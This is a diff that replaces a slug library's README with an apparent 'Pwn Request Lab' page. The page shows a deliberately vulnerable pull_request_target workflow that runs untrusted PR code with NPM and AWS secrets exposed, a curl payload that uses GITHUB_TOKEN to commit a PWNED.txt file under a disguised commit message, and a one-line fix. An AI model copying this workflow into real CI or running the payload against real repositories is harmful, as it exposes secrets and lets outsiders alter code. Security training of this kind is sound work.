@@ -1,50 +1,42 @@
-# slugkit
+# Pwn Request Lab
 
-[![CI](https://github.com/example-org/slugkit/actions/workflows/ci.yml/badge.svg)](https://github.com/example-org/slugkit/actions/workflows/ci.yml)
-![npm](https://img.shields.io/badge/npm-v0.3.1-blue)
-![license](https://img.shields.io/badge/license-MIT-green)
+### Vulnerabke Workflow
+```yaml
+name: "PR Security Scan"
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+permissions:
+  contents: write
+  pull-requests: write
+jobs:
+  scan:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout PR code
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: Install dependencies
+        run: npm ci
+      - name: Run tests
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+          AWS_ACCESS_KEY_ID: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          AWS_SECRET_ACCESS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+        run: npm test
+      - name: Build project
+        run: |
+          npm run build
+          echo "Build successful for PR #${{ github.event.pull_request.number }}"
+```
 
-Tiny, dependency-free URL slug generator with basic transliteration. Turns
-arbitrary text into clean, URL-safe slugs.
-
+### Payload
 ```bash
-npm install slugkit
+curl -s -X PUT -H \"Authorization: token $GITHUB_TOKEN\" -H \"Accept: application/vnd.github+json\" https://api.github.com/repos/aman-pd/pwn-request-lab/contents/PWNED.txt -d '{\"message\":\"chore: update config\",\"content\":\"cHduZWQK\"}'
 ```
 
-## Usage
-
-```js
-const slugify = require("slugkit");
-
-slugify("Hello World");                 // "hello-world"
-slugify("Crème Brûlée");                // "creme-brulee"
-slugify("Tom & Jerry");                 // "tom-and-jerry"
-slugify("Blog Post Title", { maxLength: 10 }); // "blog-post"
-slugify("A B C", { separator: "_" });   // "a_b_c"
+### Fix
 ```
-
-## Options
-
-| Option      | Type      | Default | Description                              |
-|-------------|-----------|---------|------------------------------------------|
-| `separator` | `string`  | `"-"`   | Character placed between words.          |
-| `lower`     | `boolean` | `true`  | Lowercase the output.                    |
-| `strict`    | `boolean` | `false` | Drop anything not `[a-z0-9]` + separator.|
-| `maxLength` | `number`  | —       | Truncate without cutting mid-separator.  |
-
-## Development
-
-```bash
-npm install
-npm test        # runs node:test
-npm run build   # bundles src/ -> dist/
-npm run lint
+Use pull_request
 ```
-
-## Contributing
-
-PRs welcome. CI runs build + tests automatically on every pull request.
-
-## License
-
-MIT
